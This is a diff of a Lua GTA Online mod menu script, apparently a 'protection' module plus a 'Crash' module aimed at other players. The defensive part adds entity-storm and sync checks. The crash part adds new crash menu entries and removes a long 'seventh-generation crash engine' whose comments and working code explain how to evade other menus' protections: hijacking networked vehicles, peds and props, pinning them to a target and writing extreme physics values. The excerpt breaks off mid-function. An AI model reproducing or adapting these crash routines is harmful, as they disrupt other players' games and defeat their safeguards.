-                        pcall(function() data = node:As(name) end)
-                        if data == nil then return nil end
+                if name ~= nil and data ~= nil then
+                    if syncOn then
                         local fn = SYNC_NODE_CHECKS[name]
-                        if fn then return fn(data, state) end
-                        return nil
-                    end)
-                    if okCheck and type(reason) == "string" then
-                        return blockSyncUpdate(ownerPid, reason)
+                        if fn then
+                            local okCheck, reason = pcall(fn, data, state)
+                            if okCheck and type(reason) == "string" then
+                                return blockSyncUpdate(ownerPid, reason)
+                            end
+                        end
+                    end
+                    if crashOn then
+                        local cfn = CRASH_NODE_CHECKS[name]
+                        if cfn then
+                            local okCheck, reason = pcall(cfn, data, state)
+                            if okCheck and type(reason) == "string" then
+                                return blockSyncUpdate(ownerPid, reason)
+                            end
+                        end
+                    end
+                    local okScan, badVal = pcall(dataHasBadNumber, data, 0, budget)
+                    if okScan and badVal == true then
+                        return blockSyncUpdate(ownerPid, "异常同步数值")
                     end
                 end
             end
         end
-        if state.attachCount > SYNC_ATTACH_MAX then
+        if syncOn and state.attachCount > SYNC_ATTACH_MAX then
             return blockSyncUpdate(ownerPid, "附着节点风暴")
         end
         return true
@@ -840,9 +827,13 @@ do
     end
 
     ------------------------------------------------------------------ 实体防护
+    local GUARD_RANGE = 150.0
+    local GUARD_RANGE2 = GUARD_RANGE * GUARD_RANGE
     local STORM_RADIUS = 12.0
     local STORM_RADIUS2 = STORM_RADIUS * STORM_RADIUS
-    local STORM_THRESHOLD = 26
+    local VEHICLE_STORM_MAX = 24
+    local PED_STORM_MAX = 32
+    local OBJECT_STORM_MAX = 48
     local ENTITY_SPEED_LIMIT2 = 2500 * 2500
 
     local function entitySpeedBad(ent)
@@ -851,17 +842,29 @@ do
         return velocityAnomaly(vel, ENTITY_SPEED_LIMIT2)
     end
 
-    local function entityModelBad(ent)
-        local m = nil
-        pcall(function() m = ENTITY.GET_ENTITY_MODEL(ent) end)
-        if type(m) ~= "number" then return false end
-        if m ~= m or m == math.huge or m == -math.huge then return true end
-        return m == 0
+    -- 实体防护只处理“其他玩家拥有的网络实体”：自己生成/刷出的载具、Ped、道具无论是否联网都不会被清理
+    local function isForeignEntity(ent, myPid)
+        if type(myPid) ~= "number" or myPid < 0 then return false end
+        local networked = false
+        pcall(function() networked = NETWORK.NETWORK_GET_ENTITY_IS_NETWORKED(ent) == true end)
+        if not networked then return false end
+        local netId = 0
+        pcall(function() netId = NETWORK.NETWORK_GET_NETWORK_ID_FROM_ENTITY(ent) or 0 end)
+        if type(netId) ~= "number" or netId <= 0 then return false end
+        local owner = nil
+        pcall(function()
+            local mgr = NetworkObjectMgr
+            if mgr == nil then return end
+            local obj = mgr.GetNetworkObject(netId, false)
+            if obj ~= nil then owner = obj.PlayerId end
+        end)
+        if type(owner) ~= "number" then return false end
+        return owner >= 0 and owner <= 31 and owner ~= myPid
     end
 
     local function doEntityGuard(force, includeObjects)
         if not nativesReady then return 0 end
-        local _, ped, veh = getContext()
+        local myPid, ped, veh = getContext()
         if ped == 0 then return 0 end
         local px, py, pz = entityCoords(ped)
         if not px then return 0 end
@@ -870,11 +873,105 @@ do
         local cap = 24
         local scanned = {}
 
+        local function tryRemove(ent, reason, kind)
+            if removed >= cap then return false end
+            scanned[ent] = true
+            if not isForeignEntity(ent, myPid) then return false end
+            if removeEntitySafe(ent) then
+                removed = removed + 1
+                ProtectStats.entitiesRemoved = ProtectStats.entitiesRemoved + 1
+                ProtectStats.lastEntityText = reason .. " · " .. kind
+                return true
+            end
+            return false
+        end
+
+        -- 载具风暴：附近被其他玩家刷出的空载具异常聚集（载具环/阿库拉环/火箭车等崩溃脚本）
+        local vehicleCount = poolCount("Vehicle")
+        local stormVeh = {}
+        for i = 0, vehicleCount - 1 do
+            local h = poolGet("Vehicle", i)
+            if h ~= 0 and h ~= veh then
+                local x, y, z = entityCoords(h)
+                if x then
+                    local dx, dy, dz = x - px, y - py, z - pz
+                    if dx * dx + dy * dy + dz * dz <= STORM_RADIUS2 then
+                        local isEmpty = false
+                        pcall(function() isEmpty = VEHICLE.GET_PED_IN_VEHICLE_SEAT(h, -1) == 0 end)
+                        if isEmpty and isForeignEntity(h, myPid) then
+                            stormVeh[#stormVeh + 1] = h
+                        end
+                    end
+                end
+            end
+        end
+        if #stormVeh > VEHICLE_STORM_MAX then
+            local overflow = math.min(#stormVeh - VEHICLE_STORM_MAX, 16)
+            for i = 1, overflow do
+                if removed >= cap then break end
+                tryRemove(stormVeh[i], "清理区域异常载具", "Vehicle")
+            end
+        end
+
+        -- NPC 风暴：附近被其他玩家刷出的 NPC 异常聚集（无效Ped/动物/猴子等崩溃脚本）
+        local pedCount = poolCount("Ped")
+        local stormPed = {}
+        for i = 0, pedCount - 1 do
+            local h = poolGet("Ped", i)
+            if h ~= 0 and h ~= ped then
+                local x, y, z = entityCoords(h)
+                if x then
+                    local dx, dy, dz = x - px, y - py, z - pz
+                    if dx * dx + dy * dy + dz * dz <= STORM_RADIUS2 then
+                        local isPlayer = false
+                        pcall(function() isPlayer = PED.IS_PED_A_PLAYER(h) == true end)
+                        if not isPlayer and isForeignEntity(h, myPid) then
+                            stormPed[#stormPed + 1] = h
+                        end
+                    end
+                end
+            end
+        end
+        if #stormPed > PED_STORM_MAX then
+            local overflow = math.min(#stormPed - PED_STORM_MAX, 16)
+            for i = 1, overflow do
+                if removed >= cap then break end
+                tryRemove(stormPed[i], "清理区域异常 NPC", "Ped")
+            end
+        end
+
+        -- 物体风暴：附近被其他玩家刷出的物体异常聚集（碎片/道具雨等崩溃脚本）
+        local includeObj = force or includeObjects
+        local objCount = 0
+        if includeObj then
+            objCount = poolCount("Object")
+            local stormObj = {}
+            for i = 0, objCount - 1 do
+                local h = poolGet("Object", i)
+                if h ~= 0 then
+                    local x, y, z = entityCoords(h)
+                    if x then
+                        local dx, dy, dz = x - px, y - py, z - pz
+                        if dx * dx + dy * dy + dz * dz <= STORM_RADIUS2 and isForeignEntity(h, myPid) then
+                            stormObj[#stormObj + 1] = h
+                        end
+                    end
+                end
+            end
+            if #stormObj > OBJECT_STORM_MAX then
+                local overflow = math.min(#stormObj - OBJECT_STORM_MAX, 16)
+                for i = 1, overflow do
+                    if removed >= cap then break end
+                    tryRemove(stormObj[i], "清理区域异常物体", "Object")
+                end
+            end
+        end
+
+        -- 逐实体校验：只处理其他玩家的网络实体（附着本机 / 异常坐标 / 异常速度）
         local function consider(ent, kind)
             if removed >= cap then return end
             if not ent or ent == 0 or ent == ped or ent == veh then return end
             if scanned[ent] then return end
-            scanned[ent] = true
 
             local exists = false
             pcall(function() exists = ENTITY.DOES_ENTITY_EXIST(ent) == true end)
@@ -886,137 +983,34 @@ do
                 if isPlayer then return end
             end
 
-            local attached = false
-            pcall(function() attached = ENTITY.IS_ENTITY_ATTACHED_TO_ENTITY(ent, ped) == true end)
-            if not attached and veh ~= 0 then
-                pcall(function() attached = ENTITY.IS_ENTITY_ATTACHED_TO_ENTITY(ent, veh) == true end)
-            end
-
             local x, y, z = entityCoords(ent)
-            local invalid = x ~= nil and coordsInvalid(x, y, z)
-            local speedBad = (not invalid) and entitySpeedBad(ent)
-            local modelBad = (not invalid) and (not speedBad) and entityModelBad(ent)
+            if x == nil then return end
 
-            if attached or invalid or speedBad or modelBad then
-                local reason = attached and "清理挂载实体"
-                    or (invalid and "清理异常坐标实体")
-                    or (speedBad and "清理异常速度实体")
-                    or "清理异常模型实体"
+            local reason = nil
+            if coordsInvalid(x, y, z) then
+                reason = "清理异常坐标实体"
+            else
+                local dx, dy, dz = x - px, y - py, z - pz
+                if dx * dx + dy * dy + dz * dz <= GUARD_RANGE2 then
+                    local attachedPed, attachedVeh = false, false
+                    pcall(function() attachedPed = ENTITY.IS_ENTITY_ATTACHED_TO_ENTITY(ent, ped) == true end)
+                    if not attachedPed and veh ~= 0 then
+                        pcall(function() attachedVeh = ENTITY.IS_ENTITY_ATTACHED_TO_ENTITY(ent, veh) == true end)
+                    end
+                    if attachedPed or attachedVeh then
+                        reason = "清理附着实体"
+                    elseif entitySpeedBad(ent) then
+                        reason = "清理异常速度实体"
+                    end
+                end
+            end
+            if reason ~= nil then
+                scanned[ent] = true
+                if not isForeignEntity(ent, myPid) then return end
                 if removeEntitySafe(ent) then
                     removed = removed + 1
                     ProtectStats.entitiesRemoved = ProtectStats.entitiesRemoved + 1
                     ProtectStats.lastEntityText = reason .. " · " .. kind
-                end
-            end
-        end
-
-        -- 载具风暴：近距离空载具异常增多时清理
-        local vehicleCount = poolCount("Vehicle")
-        local stormList = {}
-        for i = 0, vehicleCount - 1 do
-            local h = poolGet("Vehicle", i)
-            if h ~= 0 and h ~= veh then
-                local isEmpty = false
-                pcall(function() isEmpty = VEHICLE.GET_PED_IN_VEHICLE_SEAT(h, -1) == 0 end)
-                if isEmpty then
-                    local x, y, z = entityCoords(h)
-                    if x then
-                        local dx, dy, dz = x - px, y - py, z - pz
-                        if dx * dx + dy * dy + dz * dz <= STORM_RADIUS2 then
-                            stormList[#stormList + 1] = h
-                        end
-                    end
-                end
-            end
-        end
-        if #stormList > STORM_THRESHOLD then
-            local overflow = math.min(#stormList - STORM_THRESHOLD, 16)
-            for i = 1, overflow do
-                if removed >= cap then break end
-                local h = stormList[i]
-                if not scanned[h] then
-                    scanned[h] = true
-                    local exists = false
-                    pcall(function() exists = ENTITY.DOES_ENTITY_EXIST(h) == true end)
-                    if exists and removeEntitySafe(h) then
-                        removed = removed + 1
-                        ProtectStats.entitiesRemoved = ProtectStats.entitiesRemoved + 1
-                        ProtectStats.lastEntityText = "清理区域异常载具 · Vehicle"
-                    end
-                end
-            end
-        end
-
-        -- 异常 NPC 风暴：近距离 NPC 异常增多时清理
-        local pedCount = poolCount("Ped")
-        local pedStorm = {}
-        for i = 0, pedCount - 1 do
-            local h = poolGet("Ped", i)
-            if h ~= 0 and h ~= ped then
-                local isPlayer = false
-                pcall(function() isPlayer = PED.IS_PED_A_PLAYER(h) == true end)
-                if not isPlayer then
-                    local x, y, z = entityCoords(h)
-                    if x then
-                        local dx, dy, dz = x - px, y - py, z - pz
-                        if dx * dx + dy * dy + dz * dz <= 100.0 then
-                            pedStorm[#pedStorm + 1] = h
-                        end
-                    end
-                end
-            end
-        end
-        if #pedStorm > 28 then
-            local overflow = math.min(#pedStorm - 28, 12)
-            for i = 1, overflow do
-                if removed >= cap then break end
-                local h = pedStorm[i]
-                if not scanned[h] then
-                    scanned[h] = true
-                    local exists = false
-                    pcall(function() exists = ENTITY.DOES_ENTITY_EXIST(h) == true end)
-                    if exists and removeEntitySafe(h) then
-                        removed = removed + 1
-                        ProtectStats.entitiesRemoved = ProtectStats.entitiesRemoved + 1
-                        ProtectStats.lastEntityText = "清理区域异常 NPC · Ped"
-                    end
-                end
-            end
-        end
-
-        -- 异常物体风暴：近距离物体异常增多时清理
-        local includeObj = force or includeObjects
-        local objCount = 0
-        if includeObj then
-            objCount = poolCount("Object")
-            local objStorm = {}
-            for i = 0, objCount - 1 do
-                local h = poolGet("Object", i)
-                if h ~= 0 then
-                    local x, y, z = entityCoords(h)
-                    if x then
-                        local dx, dy, dz = x - px, y - py, z - pz
-                        if dx * dx + dy * dy + dz * dz <= 36.0 then
-                            objStorm[#objStorm + 1] = h
-                        end
-                    end
-                end
-            end
-            if #objStorm > 60 then
-                local overflow = math.min(#objStorm - 60, 12)
-                for i = 1, overflow do
-                    if removed >= cap then break end
-                    local h = objStorm[i]
-                    if not scanned[h] then
-                        scanned[h] = true
-                        local exists = false
-                        pcall(function() exists = ENTITY.DOES_ENTITY_EXIST(h) == true end)
-                        if exists and removeEntitySafe(h) then
-                            removed = removed + 1
-                            ProtectStats.entitiesRemoved = ProtectStats.entitiesRemoved + 1
-                            ProtectStats.lastEntityText = "清理区域异常物体 · Object"
-                        end
-                    end
                 end
             end
         end
@@ -1038,7 +1032,6 @@ do
     ------------------------------------------------------------------ 自身防护
     local SELF_SPEED_LIMIT2 = 2500 * 2500
     local lastSafePos = nil
-    local lastSelfLogMs = 0
 
     local function doSelfGuard()
         if not nativesReady then return 0 end
@@ -1046,7 +1039,6 @@ do
         if ped == 0 then return 0 end
         local x, y, z = entityCoords(ped)
         if not x then return 0 end
-        local now = protectNowMs()
         local restored = 0
 
         local invalid = coordsInvalid(x, y, z)
@@ -1069,13 +1061,22 @@ do
                 ProtectStats.selfRestores = ProtectStats.selfRestores + 1
                 ProtectStats.lastEntityText = "自身回滚 · 位置已恢复"
                 addProtectLog("自身", "本地位置异常，已回滚到安全坐标")
-                if now - lastSelfLogMs >= 1500 then
-                    lastSelfLogMs = now
-                    log("检测到本地位置异常，已回滚到安全坐标")
-                end
             end
         else
             lastSafePos = { x = x, y = y, z = z }
+        end
+
+        -- 解除被恶意附着（只处理被挂到其他 Ped / 物体上的情况；坐在载具里不算，避免干扰正常驾驶）
+        local attachedPed, attachedObj = false, false
+        pcall(function() attachedPed = ENTITY.IS_ENTITY_ATTACHED_TO_ANY_PED(ped) == true end)
+        pcall(function() attachedObj = ENTITY.IS_ENTITY_ATTACHED_TO_ANY_OBJECT(ped) == true end)
+        if attachedPed or attachedObj then
+            pcall(function() ENTITY.DETACH_ENTITY(ped, true, true) end)
+            pcall(function() ENTITY.SET_ENTITY_VELOCITY(ped, 0.0, 0.0, 0.0) end)
+            restored = restored + 1
+            ProtectStats.selfRestores = ProtectStats.selfRestores + 1
+            ProtectStats.lastEntityText = "自身回滚 · 已解除异常附着"
+            addProtectLog("自身", "本地角色被异常附着，已解除")
         end
 
         -- 速度异常清零（本地 Ped 与所在载具）
@@ -1087,10 +1088,6 @@ do
             ProtectStats.selfRestores = ProtectStats.selfRestores + 1
             ProtectStats.lastEntityText = "自身回滚 · 速度已清零 · " .. tag
             addProtectLog("自身", "本地速度异常，已清零 · " .. tag)
-            if now - lastSelfLogMs >= 1500 then
-                lastSelfLogMs = now
-                log("检测到本地速度异常，已清零 · " .. tag)
-            end
             return true
         end
         if clampVelocity(ped, "Ped") then restored = restored + 1 end
@@ -1166,7 +1163,6 @@ do
             if now - lastCollideLogMs >= 1500 then
                 lastCollideLogMs = now
                 addProtectLog("碰撞", "阻断与" .. reason .. "的碰撞")
-                log("已阻断碰撞 · " .. reason)
             end
             return false
         end
@@ -1210,6 +1206,7 @@ do
             eventBuckets[i] = nil
             eventQuarantine[i] = nil
             syncCreateBuckets[i] = nil
+            eventUnknownBuckets[i] = nil
         end
         lastSafePos = nil
     end
@@ -1229,7 +1226,6 @@ do
             if ok and type(r) == "number" then removed = r end
         end
         ProtectStats.lastEntityText = "手动清理完成 · 移除 " .. tostring(removed) .. " 个实体"
-        toast("已执行清理", 2200)
     end
 
     actionClearStats = function()
@@ -1242,7 +1238,6 @@ do
         ProtectStats.collisionBlocks = 0
         ProtectStats.lastEventText = "无"
         ProtectStats.lastEntityText = "无"
-        toast("统计已清空", 1800)
     end
 end
 --==========================================================================
@@ -1276,28 +1271,13 @@ local Crash = {
         { id = "holyv1",       label = "圣裁V1" },
         { id = "holyv2",       label = "圣裁V2" },
         { id = "poolcrash",    label = "对象池崩溃" },
-        { id = "paraveh",    label = "寄生载具崩溃" },
-        { id = "paraped",    label = "寄生Ped崩溃" },
-        { id = "paraobj",    label = "寄生道具崩溃" },
-        { id = "hijackveh",  label = "劫持载具崩溃" },
-        { id = "pintoggle",  label = "钉选抖动崩溃" },
-        { id = "pinpool",    label = "钉选池耗尽崩溃" },
-        { id = "attachloop", label = "附着成环崩溃" },
-        { id = "attachdeep", label = "附着深链崩溃" },
-        { id = "attachfan",  label = "附着扇出崩溃" },
-        { id = "attachped",  label = "附着目标崩溃" },
-        { id = "coordstack", label = "同点堆叠崩溃" },
-        { id = "scalezero",  label = "零缩放堆叠崩溃" },
-        { id = "physmass",   label = "质量叠加崩溃" },
-        { id = "angwild",    label = "角速度叠加崩溃" },
-        { id = "quatnull",   label = "四元数归零崩溃" },
-        { id = "slowdrip",   label = "慢滴叠加崩溃" },
-        { id = "jitterstack",label = "抖动叠加崩溃" },
-        { id = "typechurn",  label = "类型轮换崩溃" },
-        { id = "legitmix",   label = "合法模型叠加崩溃" },
-        { id = "splitowner", label = "归属分散崩溃" },
-        { id = "sesustain",  label = "持续洪泛崩溃" },
-        { id = "ptfx",       label = "PTFX崩溃" },
+        { id = "sesustain",    label = "持续洪泛崩溃" },
+        { id = "carlight",     label = "车灯崩溃" },
+        { id = "carlight2",    label = "车灯崩溃V2" },
+        { id = "sirencrash",   label = "警灯爆闪崩溃" },
+        { id = "tyrecrash",    label = "胎烟焚烧崩溃" },
+        { id = "flicker",      label = "霓虹频闪崩溃" },
+        { id = "searchlight",  label = "探照灯崩溃" },
     },
     labels = {},
 }
@@ -1380,6 +1360,7 @@ do
             ENTITY.DETACH_ENTITY(ent, true, true)
             ENTITY.SET_ENTITY_AS_MISSION_ENTITY(ent, true, true)
             ENTITY.DELETE_ENTITY(ent)
+            ENTITY.SET_ENTITY_AS_NO_LONGER_NEEDED(ent)
         end)
     end
 
@@ -2556,943 +2537,6 @@ do
     Crash.log = crashLog
     Crash.toast = crashToast
 
-    ------------------------------------------------------------------ 第七代崩溃引擎：实体叠加 · 抗防护
-    -- 思路（针对"别的菜单会防护实体叠加"重新设计）：
-    --   常规实体叠加 = 新建一堆实体 → 对端在 CAN_APPLY_NODE_DATA 里按 创建包 / 模型黑名单 /
-    --   速率 / 数量 直接拒绝，堆得再多也落不了地。本代不堆"新建"，改打四个盲区：
-    --   A 寄生已有实体（6 项）：池子里已经存在、已经同步给目标的实体（街上载具 / 行人 / 道具）
-    --     不产生任何创建包，只产生更新包，isCreate 防护整条失效；抢控制权 + 钉选 + 极值改写。
-    --   B 钉选与拓扑（6 项）：SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER 是"让对端本地保留克隆"
-    --     的开关，对端克隆由它自己的引擎本地创建，不走收到的创建包；钉选/取消反复抖动 = 对端
-    --     本地反复克隆销毁；永久钉选 = 克隆池只进不出；互附成环 / 深链 / 扇出 / 非法骨骼
-    --     只用 2~80 个实体，靠结构而不是数量。
-    --   C 物理极值叠加（3 项）：同点堆叠 + 质量 / 角速度 / 四元数写极值，打碰撞与刚体求解。
-    --   D 反检测叠加（5 项）：慢滴（低于洪泛阈值）、抖动间隔、类型轮换、只用合法模型、
-    --     归属分散，专门绕开"按速率 / 按类型 / 按模型 / 按发送者"的计数型防护。
-    --   自保：本机 Ped / 观战目标 Ped 永不作为宿主；实体照旧走 trackAdd，结束后统一清理。
-
-    local function crash7LocalPid()
-        local id = -1
-        pcall(function() id = GTA.GetLocalPlayerId() or -1 end)
-        if type(id) ~= "number" or id < 0 or id > 31 then id = Online.myId end
-        if type(id) ~= "number" or id < 0 or id > 31 then id = getLocalPlayerIdSafe() end
-        if type(id) ~= "number" or id < 0 or id > 31 then id = 0 end
-        return id
-    end
-
-    local function crash7LocalPed()
-        local ped = 0
-        pcall(function() ped = PLAYER.PLAYER_PED_ID() or 0 end)
-        if type(ped) ~= "number" or ped == 0 then
-            ped = 0
-            pcall(function()
-                local lp = GTA.GetLocalPed()
-                if lp then ped = GTA.PointerToHandle(lp) or 0 end
-            end)
-        end
-        if type(ped) ~= "number" then ped = 0 end
-        return ped
-    end
-
-    -- 池子返回的可能是句柄，也可能是 CPointer / CPhysical 对象，统一转成实体句柄。
-    local function crash7Handle(raw)
-        if type(raw) == "number" then return raw end
-        if raw == nil then return 0 end
-        local h = 0
-        pcall(function() h = GTA.PointerToHandle(raw) or 0 end)
-        if type(h) ~= "number" or h == 0 then
-            pcall(function()
-                local addr = raw:GetAddress()
-                h = GTA.PointerToHandle(addr) or 0
-            end)
-        end
-        if type(h) ~= "number" then h = 0 end
-        return h
-    end
-
-    -- 本机 Ped / 目标 Ped / 观战目标 Ped 一律不作为攻击实体。
-    local function crash7Safe(ent, pid)
-        if type(ent) ~= "number" or ent == 0 then return false end
-        if ent == crash7LocalPed() then return false end
-        local tped = 0
-        pcall(function() tped = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(pid) or 0 end)
-        if tped ~= 0 and ent == tped then return false end
-        local spec = Crash.spectate
-        if type(spec) == "table" and type(spec.pid) == "number" and spec.pid >= 0 then
-            local sp = 0
-            pcall(function() sp = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(spec.pid) or 0 end)
-            if sp ~= 0 and ent == sp then return false end
-        end
-        return true
-    end
-
-    -- 从游戏池里抓"已经存在且已联网"的实体（寄生用，不产生任何创建包）。
-    local function crash7Grab(kind, maxN, pid, used)
-        local out = {}
-        if not PoolMgr then return out end
-        local getter = PoolMgr["GetC" .. kind] or PoolMgr["Get" .. kind]
-        if type(getter) ~= "function" then return out end
-        local n = poolCount(kind)
-        if type(n) ~= "number" or n <= 0 then return out end
-        for i = 1, n do
-            if #out >= maxN then break end
-            local raw = nil
-            pcall(function() raw = getter(i) end)
-            local h = crash7Handle(raw)
-            if h ~= 0 and not used[h] and crash7Safe(h, pid) then
-                local netId = 0
-                pcall(function() netId = NETWORK.NETWORK_GET_NETWORK_ID_FROM_ENTITY(h) or 0 end)
-                if type(netId) == "number" and netId > 0 then
-                    used[h] = true
-                    out[#out + 1] = h
-                end
-            end
-        end
-        return out
-    end
-
-    local function crash7NetId(ent, kind)
-        local netId = 0
-        pcall(function()
-            if kind == "ped" then
-                netId = NETWORK.PED_TO_NET(ent) or 0
-            elseif kind == "veh" then
-                netId = NETWORK.VEH_TO_NET(ent) or 0
-            else
-                netId = NETWORK.OBJ_TO_NET(ent) or 0
-            end
-            if netId == 0 then netId = NETWORK.NETWORK_GET_NETWORK_ID_FROM_ENTITY(ent) or 0 end
-        end)
-        if type(netId) ~= "number" then netId = 0 end
-        return netId
-    end
-
-    -- 抢控制权 + 锁迁移 + 钉选给目标（让目标本地保留克隆）。
-    local function crash7Net(ent, kind, pid, keepColl)
-        local netId = 0
-        pcall(function()
-            NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(ent)
-            netId = crash7NetId(ent, kind)
-            if netId > 0 then
-                NETWORK.SET_NETWORK_ID_CAN_MIGRATE(netId, false)
-                if type(pid) == "number" and pid >= 0 and pid <= 31 then
-                    NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(netId, pid, true)
-                end
-            end
-            if not keepColl then
-                pcall(function() NETWORK.SET_ENTITY_LOCALLY_INVISIBLE(ent) end)
-                pcall(function() ENTITY.SET_ENTITY_COLLISION(ent, false, false) end)
-            end
-        end)
-        return netId
-    end
-
-    local function crash7Place(ent, x, y, z)
-        local ok = pcall(function()
-            ENTITY.SET_ENTITY_COORDS_NO_OFFSET(ent, x, y, z, false, false, false)
-        end)
-        return ok
-    end
-
-    local function crash7Spawn(kind, hash, x, y, z, heading)
-        if type(hash) ~= "number" or hash == 0 then return 0 end
-        local h = 0
-        pcall(function()
-            if kind == "veh" then
-                h = GTA.SpawnVehicle(hash, x, y, z, heading or 0.0, true, false) or 0
-            elseif kind == "ped" then
-                h = GTA.CreatePed(hash, 26, x, y, z, heading or 0.0, true, false) or 0
-            elseif kind == "world" then
-                h = GTA.CreateWorldObject(hash, x, y, z, true, true) or 0
-            else
-                h = GTA.CreateObject(hash, x, y, z, true, true) or 0
-            end
-        end)
-        if type(h) ~= "number" then h = 0 end
-        if h ~= 0 then
-            trackAdd(h)
-            pcall(function() ENTITY.SET_ENTITY_AS_MISSION_ENTITY(h, true, true) end)
-        end
-        return h
-    end
-
-    local function crash7EntObj(ent)
-        local obj = nil
-        pcall(function()
-            local ptr = GTA.HandleToPointer(ent)
-            if ptr then obj = CEntity.FromAddress(ptr:GetAddress()) end
-        end)
-        return obj
-    end
-
-    -- 模型池：只用最常见的合法模型，模型黑名单不命中。
-    local CRASH7_VEH = {
-        J("adder", 0xB779A091), J("zentorno", 0xAC5DF515), J("police", 0x79FBB0C5),
-        J("dinghy", 0x107F392C), J("buzzard", 0x2F03547B), J("chernobog", 0xD6BC7523),
-        J("insurgent", 0x9114EADA), J("rhino", 0x2EA68690),
-    }
-    local CRASH7_LEGIT_VEH = {
-        J("adder", 0xB779A091), J("zentorno", 0xAC5DF515), J("police", 0x79FBB0C5),
-        J("dinghy", 0x107F392C), J("buzzard", 0x2F03547B),
-    }
-    local CRASH7_OBJ = {
-        J("prop_bench_01a", 0), J("prop_bin_01a", 0),
-        J("prop_beach_bbq", 0), J("prop_barrel_02a", 0),
-    }
-    local CRASH7_LEGIT_OBJ = {
-        J("prop_bench_01a", 0), J("prop_bin_01a", 0), J("prop_beach_bbq", 0),
-    }
-    local CRASH7_PED = {
-        J("a_m_y_business_01", 0), J("s_m_y_cop_01", 0), J("a_m_m_farmer_01", 0),
-    }
-
-    ------------------------------------------------------------------ 1. 寄生载具崩溃
-    -- 抓池子里已渲染的联网载具（不新建、不产生创建包），钉选给目标后全部挪到目标脚下、
-    -- 速度 ±300、角速度 ±3.4e38、碰撞全开：目标收到的是"已存在实体"的更新包，isCreate 防护不触发。
-    local function crash7Paraveh(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        crashShieldOn("寄生载具")
-        local used = {}
-        local ents = crash7Grab("Vehicle", 40, pid, used)
-        if #ents == 0 then return false, "附近无可寄生载具" end
-        local pinned, moved = 0, 0
-        for i = 1, #ents do
-            local e = ents[i]
-            if crash7Net(e, "veh", pid, true) > 0 then pinned = pinned + 1 end
-            local a = (i / #ents) * 6.28318
-            if crash7Place(e, pos.x + math.cos(a) * 0.25, pos.y + math.sin(a) * 0.25, pos.z + 0.15) then
-                moved = moved + 1
-            end
-            pcall(function() ENTITY.SET_ENTITY_VELOCITY(e, (math.random() - 0.5) * 300.0, (math.random() - 0.5) * 300.0, 80.0) end)
-            pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(e, 3.4e38, -3.4e38, 3.4e38) end)
-            pcall(function() ENTITY.SET_ENTITY_COLLISION(e, true, true) end)
-            Script.Yield(4)
-        end
-        return true, "寄生载具 " .. tostring(#ents) .. " 辆 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
-    end
-
-    ------------------------------------------------------------------ 2. 寄生Ped崩溃
-    -- 抓池子里已渲染的联网 Ped，钉选后全部堆到目标身上 + 布娃娃极值（时长 -1、类型 255、坠落速度 ±3.4e38）。
-    local function crash7Paraped(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        crashShieldOn("寄生Ped")
-        local used = {}
-        local ents = crash7Grab("Ped", 40, pid, used)
-        if #ents == 0 then return false, "附近无可寄生Ped" end
-        local pinned, moved = 0, 0
-        for i = 1, #ents do
-            local e = ents[i]
-            if crash7Net(e, "ped", pid, true) > 0 then pinned = pinned + 1 end
-            local a = (i / #ents) * 6.28318
-            if crash7Place(e, pos.x + math.cos(a) * 0.3, pos.y + math.sin(a) * 0.3, pos.z) then moved = moved + 1 end
-            pcall(function()
-                PED.SET_PED_TO_RAGDOLL_WITH_FALL(e, 2147483647, 2147483647, 255,
-                    pos.x, pos.y, pos.z, 3.4e38, 3.4e38, -3.4e38, 3.4e38, 0.0, 0.0, 0.0)
-            end)
-            pcall(function() PED.SET_PED_TO_RAGDOLL(e, -1, -1, 255, false, false, false) end)
-            Script.Yield(4)
-        end
-        return true, "寄生Ped " .. tostring(#ents) .. " 个 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
-    end
-
-    ------------------------------------------------------------------ 3. 寄生道具崩溃
-    -- 抓池子里已渲染的联网道具（最多 60 个），钉选后全部压到目标坐标 + 速度/角速度极值。
-    local function crash7Paraobj(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        crashShieldOn("寄生道具")
-        local used = {}
-        local ents = crash7Grab("Object", 60, pid, used)
-        if #ents == 0 then return false, "附近无可寄生道具" end
-        local pinned, moved = 0, 0
-        for i = 1, #ents do
-            local e = ents[i]
-            if crash7Net(e, "obj", pid, true) > 0 then pinned = pinned + 1 end
-            if crash7Place(e, pos.x, pos.y, pos.z + 0.1) then moved = moved + 1 end
-            pcall(function() ENTITY.SET_ENTITY_VELOCITY(e, 3.4e38, -3.4e38, 3.4e38) end)
-            pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(e, 3.4e38, 3.4e38, -3.4e38) end)
-            Script.Yield(3)
-        end
-        return true, "寄生道具 " .. tostring(#ents) .. " 个 / 钉选 " .. tostring(pinned) .. " / 挪位 " .. tostring(moved)
-    end
-
-    ------------------------------------------------------------------ 4. 劫持载具崩溃
-    -- 不打自己造的实体，直接打目标屁股底下的载具：抢控制权 + 钉选给目标（目标本来就在车里，
-    -- 对端必须应用这些更新），再把前向速度 / 最高速度 / 引擎与车身血量 / 损伤 / 爆胎 / 脏污
-    -- 全部写成极值，共 80 轮持续 1.6 秒。
-    local function crash7Hijackveh(pid)
-        local pos, tped = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        crashShieldOn("劫持载具")
-        local veh = 0
-        if type(tped) == "number" and tped ~= 0 then
-            pcall(function() veh = VEHICLE.GET_VEHICLE_PED_IS_IN(tped, false) or 0 end)
-        end
-        if type(veh) ~= "number" or veh == 0 then
-            pcall(function()
-                local lv = GTA.GetLocalVehicle()
-                if lv then veh = GTA.PointerToHandle(lv) or 0 end
-            end)
-        end
-        if type(veh) ~= "number" or veh == 0 then return false, "目标不在载具内" end
-        local netId = crash7Net(veh, "veh", pid, true)
-        local rounds = 0
-        for round = 1, 80 do
-            pcall(function() NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(veh) end)
-            pcall(function() VEHICLE.SET_VEHICLE_FORWARD_SPEED(veh, 3.4e38) end)
-            pcall(function() VEHICLE.SET_VEHICLE_MAX_SPEED(veh, 3.4e38) end)
